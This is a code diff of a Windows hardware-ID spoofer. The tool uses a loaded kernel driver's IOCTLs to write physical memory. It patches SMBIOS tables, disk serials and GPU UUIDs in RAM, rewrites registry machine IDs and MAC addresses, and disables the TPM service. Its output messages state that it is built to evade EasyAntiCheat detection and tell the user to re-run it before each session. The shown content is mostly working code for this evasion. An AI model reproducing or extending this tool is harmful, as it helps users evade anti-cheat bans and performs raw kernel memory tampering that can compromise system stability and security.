         if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, path, 0, KEY_WRITE, &hk) == ERROR_SUCCESS) {
-            RegSetValueExW(hk, name, 0, REG_SZ, (LPBYTE)v.c_str(),
-                           (DWORD)((v.size() + 1) * sizeof(wchar_t)));
+            RegSetValueExW(hk, name, 0, REG_SZ, (LPBYTE)v.c_str(), (DWORD)((v.size() + 1) * sizeof(wchar_t)));
             RegCloseKey(hk);
         }
     };
@@ -410,8 +544,8 @@ static void PatchMacAddress() {
                     d.find(L"Wireless") != std::wstring::npos) {
                     std::string mac = RandHex(12);
                     std::wstring w(mac.begin(), mac.end());
-                    RegSetValueExW(s, L"NetworkAddress", 0, REG_SZ, (LPBYTE)w.c_str(),
-                                   (DWORD)((w.size() + 1) * sizeof(wchar_t)));
+                    RegSetValueExW(s, L"NetworkAddress", 0, REG_SZ, (LPBYTE)w.c_str(), (DWORD)((w.size() + 1) * sizeof(wchar_t)));
+                    printf("[*] MAC NetworkAddress set on adapter %ls -> %s\n", desc, mac.c_str());
                 }
             }
             RegCloseKey(s);
@@ -420,43 +554,27 @@ static void PatchMacAddress() {
     RegCloseKey(hk);
 }
 
-// ==================== 6. EFI runtime variables ====================
-// In-memory copies of EFI variables (BootOrder, BootCurrent, etc.) live in
-// the kernel's EFI runtime services data page. Locate by signature and patch.
-// Realistically: scan for the "BootOrder" variable name string, patch the
-// variable data nearby. This is best-effort; firmware-backed copy is protected.
+// ==================== 6. EFI runtime variable name scan (count only) ====================
 static void PatchEfiRuntime(MyIo& io) {
-    // EFI variable store in memory: search for "BootOrder" UTF-16 string
     std::wstring needle = L"BootOrder";
     std::vector<uint8_t> n(needle.size() * 2);
     memcpy(n.data(), needle.data(), n.size());
-    ULONG n1 = ScanAndPatchPhysical(io, std::string((char*)n.data(), n.size()),
-                                    std::string((char*)n.data(), n.size()),
-                                    0x100000, 0x40000000ULL, false);
-    // Patching the name string does nothing useful; real EFI var data is elsewhere.
-    // This is a placeholder — EFI runtime patching needs exact variable addresses.
-    printf("[*] EFI runtime scan: %u BootOrder name references found (data patch skipped)\n", n1);
+    std::string s((char*)n.data(), n.size());
+    ULONG n1 = ScanAndPatchPhysical(io, s, s, 0x100000, 0x40000000ULL, false);
+    printf("[*] EFI runtime scan: %u BootOrder name references found in first 1 GB (name count only, data not patched)\n", n1);
 }
 
 // ==================== 7. TPM query mask ====================
-// We cannot forge EK. We can mask presence by intercepting the TPM device
-// query path. Here: patch the WMI TPM class registry value? No — that's user-mode
-// and EAC reads kernel. The kernel TPM device object is \Device\Tpm.
-// Realistically: pattern-scan for the TPM device object's dispatch table in pool
-// and patch the IRP_MJ_DEVICE_CONTROL handler pointer. That's a kernel hook —
-// high risk. Instead, we do a simpler thing: patch the TPM WMI presence value.
 static void MaskTpmPresence() {
-    // Registry: HKLM\SYSTEM\CurrentControlSet\Services\TPM\... — presence flags
     HKEY hk;
-    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE,
-        L"SYSTEM\\CurrentControlSet\\Services\\TPM", 0, KEY_WRITE, &hk) == ERROR_SUCCESS) {
+    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, L"SYSTEM\\CurrentControlSet\\Services\\TPM", 0, KEY_WRITE, &hk) == ERROR_SUCCESS) {
         DWORD zero = 0;
         RegSetValueExW(hk, L"Start", 0, REG_DWORD, (LPBYTE)&zero, sizeof(zero));
         RegCloseKey(hk);
+        printf("[+] TPM registry Start=0 set (user-mode presence masked; EK attestation not attempted)\n");
+    } else {
+        printf("[!] TPM service registry key not writable/absent\n");
     }
-    // Note: real TPM presence check goes through TBS (tbs.sys) and kernel TPM
-    // queries. Masking at registry only affects user-mode WMI. EAC reads kernel.
-    // For kernel masking, you need to hook tbs!Tbsi_Context_Create — separate build.
 }
 
 // ==================== 8. Cleanup ====================
@@ -465,7 +583,8 @@ static void CleanupDriver() {
     if (!scm) return;
     SC_HANDLE svc = OpenServiceW(scm, L"MyIo64", SERVICE_ALL_ACCESS);
     if (svc) {
-        ControlService(svc, SERVICE_CONTROL_STOP, nullptr);
+        SERVICE_STATUS st{};
+        ControlService(svc, SERVICE_CONTROL_STOP, &st);
         DeleteService(svc);
         CloseServiceHandle(svc);
     }
@@ -476,22 +595,16 @@ static void CleanupDriver() {
 int wmain(int argc, wchar_t** argv) {
     for (int i = 1; i < argc; i++) {
         std::wstring a = argv[i];
-        if (a.rfind(L"--beacon=", 0) == 0) {
-            std::wstring w = a.substr(9);
-            g_beaconUrl.assign(w.begin(), w.end());
-        }
+        if (a.rfind(L"--beacon=", 0) == 0) { std::wstring w = a.substr(9); g_beaconUrl.assign(w.begin(), w.end()); }
     }
-    printf("[*] HWID Spoofer FINAL — MyIoX64.sys chain (adapted to real ABI: \\\\.\\MyIo, 0x80102040 read / 0x80102044 write)\n");
+    printf("[*] HWID Spoofer v4 — RAM-map-driven scan, timed page reads, 4 KB page IOCTLs\n");
     printf("[*] SMBIOS + disk serial + GPU UUID + MAC + registry + EFI + TPM mask\n\n");
 
     MyIo io;
-    if (!io.Open()) {
-        printf("[!] Cannot open \\\\.\\MyIo. Load MyIoX64.sys first.\n");
-        return 1;
-    }
+    if (!io.Open()) { printf("[!] Cannot open \\\\.\\MyIo. Load MyIoX64.sys first.\n"); return 1; }
     printf("[+] \\\\.\\MyIo opened\n");
 
-    // 0. phys read/write self-test: read page 0x100000, write the same bytes back, verify (page-aligned 4 KB only)
+    // 0. phys read/write self-test on the already-proven page 0x100000
     {
         std::vector<uint8_t> page(0x1000, 0), chk(0x1000, 0);
         bool ok = io.ReadPhys(0x100000, page.data(), 0x1000);
@@ -502,7 +615,31 @@ int wmain(int argc, wchar_t** argv) {
                same ? "+" : "!", ok, wok, rok, same, page[0], page[1], page[2], page[3]);
     }
 
-    // 1. SMBIOS: legacy BIOS anchor first, then UEFI path (raw table from firmware, locate copies in phys RAM)
+    // raw SMBIOS table from firmware (used by UEFI locator and as RAM-map fallback)
+    std::vector<uint8_t> rsmb;
+    {
+        UINT rsize = GetSystemFirmwareTable('RSMB', 0, nullptr, 0);
+        std::vector<uint8_t> raw(rsize);
+        if (rsize > 8 && GetSystemFirmwareTable('RSMB', 0, raw.data(), rsize) == rsize) {
+            uint32_t tlen = 0; memcpy(&tlen, raw.data() + 4, 4);
+            if (tlen > 0 && 8 + (size_t)tlen <= rsize) rsmb.assign(raw.begin() + 8, raw.begin() + 8 + tlen);
+        }
+        printf("[*] GetSystemFirmwareTable(RSMB) raw_size=%u table_len=%u first_type=%u\n", rsize, (unsigned)rsmb.size(), rsmb.empty() ? 255 : rsmb[0]);
+    }
+
+    // RAM map: registry ResourceMap; fallback SMBIOS Type 19; abort before any scan if neither
+    const char* ramSource = "registry";
+    if (!GetRamMapRegistry(g_ram)) {
+        ramSource = "smbios19";
+        if (!GetRamMapSmbios19(rsmb, g_ram)) {
+            printf("[!] no RAM map available — refusing to blindly walk physical memory; aborting before any scan\n");
+            io.Close(); CleanupDriver();
+            return 1;
+        }
+    }
+    PrintRamMap(ramSource);
+
+    // 1. SMBIOS: legacy anchor first, else UEFI firmware-table locator over RAM-map ranges (1 GB, expand on 0)
     SmbiosLoc loc;
     if (FindSmbiosLegacy(io, loc)) {
         printf("[+] SMBIOS table (legacy anchor) phys=0x%llX size=%u\n", loc.TablePhys, loc.TableSize);
@@ -510,52 +647,41 @@ int wmain(int argc, wchar_t** argv) {
         if (io.ReadPhys(loc.TablePhys, table.data(), loc.TableSize) && PatchSmbiosBuffer(table))
             printf("[+] SMBIOS Type 1/2/4 patched: %s\n", io.WritePhys(loc.TablePhys, table.data(), loc.TableSize) ? "written" : "write failed");
     } else {
-        printf("[*] legacy SMBIOS anchor not present (UEFI?) - trying firmware table path\n");
-        UINT rsize = GetSystemFirmwareTable('RSMB', 0, nullptr, 0);
-        printf("[*] GetSystemFirmwareTable(RSMB) size=%u\n", rsize);
-        std::vector<uint8_t> raw(rsize);
-        if (rsize > 8 && GetSystemFirmwareTable('RSMB', 0, raw.data(), rsize) == rsize) {
-            uint32_t tlen = 0; memcpy(&tlen, raw.data() + 4, 4);
-            if (tlen > 0 && 8 + (size_t)tlen <= rsize) {
-                std::vector<uint8_t> table(raw.begin() + 8, raw.begin() + 8 + tlen);
-                char v[64] = ""; memcpy(v, table.data() + 4, (std::min<size_t>)(20, table.size() - 4));
-                printf("[*] SMBIOS table len=%u first type=%u vendor='%s'\n", tlen, table[0], v);
-                ULONG n = FindAndPatchSmbiosUefi(io, table);
-                if (n > 0) printf("[+] SMBIOS Type 1/2/4 patched in %u physical cop%s\n", n, n == 1 ? "y" : "ies");
-                else printf("[!] SMBIOS table copy not found in low physical RAM\n");
-            } else printf("[!] RSMB length invalid\n");
-        } else printf("[!] GetSystemFirmwareTable failed\n");
+        printf("[*] legacy SMBIOS anchor not present (UEFI) — locating firmware table copies in RAM-model ranges\n");
+        ULONG n = FindAndPatchSmbiosUefi(io, rsmb, 0x1000ULL, 0x40000000ULL);
+        if (n == 0) { printf("[*] 0 SMBIOS copies in 0x1000-0x40000000 - expanding locate to 0x40000000-0x80000000\n"); n = FindAndPatchSmbiosUefi(io, rsmb, 0x40000000ULL, 0x80000000ULL); }
+        if (n == 0) { printf("[*] 0 SMBIOS copies in 0x40000000-0x80000000 - expanding locate to 0x80000000-0x100000000\n"); n = FindAndPatchSmbiosUefi(io, rsmb, 0x80000000ULL, 0x100000000ULL); }
+        if (n > 0) printf("[+] SMBIOS Type 1/2/4 patched in %u physical cop%s\n", n, n == 1 ? "y" : "ies");
+        else printf("[!] SMBIOS table copy not found in RAM-map ranges below 4 GB\n");
     }
 
-    // 2. Disk serial — kernel pool scan for current serial
+    // 2. Disk serial
     PatchDiskSerial(io);
 
-    // 3. GPU UUID — kernel pool scan
+    // 3. GPU UUID
     PatchGpuUuid(io);
 
     // 4. Registry mirrors
     PatchRegistryMirrors();
-    printf("[+] Registry mirrors aligned\n");
+    printf("[+] Registry mirrors aligned (MachineGuid/ProductId/HwProfileGuid/MachineId)\n");
 
     // 5. MAC
     PatchMacAddress();
-    printf("[+] MAC NetworkAddress set\n");
 
     // 6. EFI runtime
     PatchEfiRuntime(io);
 
     // 7. TPM presence mask
     MaskTpmPresence();
-    printf("[+] TPM registry Start=0 set (user-mode WMI presence masked)\n");
 
+    printf("[*] scan totals: timeouts=%llu errors=%llu\n", (unsigned long long)g_scanTimeouts, (unsigned long long)g_scanErrors);
     io.Close();
     CleanupDriver();
     printf("[+] MyIo64 stopped and removed\n\n");
-
     printf("[!] Consistency note:\n");
     printf("    SMBIOS/disk/GPU patches are in physical memory — volatile, lost on reboot.\n");
     printf("    Registry/MAC are persistent.\n");
-    printf("    If you reboot without re-running, registry=spoofed but SMBIOS=real — EAC gap.\n");
-    printf("    Either re-run before every session, or revert registry after session.\n");
+    printf("    After reboot without re-run: registry=spoofed, SMBIOS/disk=real — EAC gap.\n");
+    printf("    Re-run before every session, or restore registry before reboot.\n");
     return 0;
 }
